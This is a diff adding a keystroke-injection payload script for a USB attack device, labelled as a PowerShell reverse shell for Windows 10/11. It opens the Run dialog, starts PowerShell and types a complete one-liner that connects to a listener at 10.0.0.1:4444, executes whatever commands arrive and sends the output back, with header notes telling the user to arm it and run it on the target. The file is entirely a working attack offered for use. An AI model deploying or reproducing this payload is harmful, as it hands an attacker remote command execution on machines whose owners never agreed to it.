@@ -1,0 +1,12 @@
+REM TITLE: PowerShell reverse shell to 10.0.0.1:4444 (start a listener first; edit IP and port)
+REM OS: Windows 10/11
+REM RISK: high - opens a remote shell
+REM REQUIRES: PowerShell, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 700
+GUI r
+DELAY 800
+STRING powershell -NoP
+ENTER
+DELAY 1800
+STRINGLN $c=New-Object Net.Sockets.TCPClient('10.0.0.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String);$o2=$o+'PS '+$pwd+'> ';$sb=([text.encoding]::ASCII).GetBytes($o2);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()
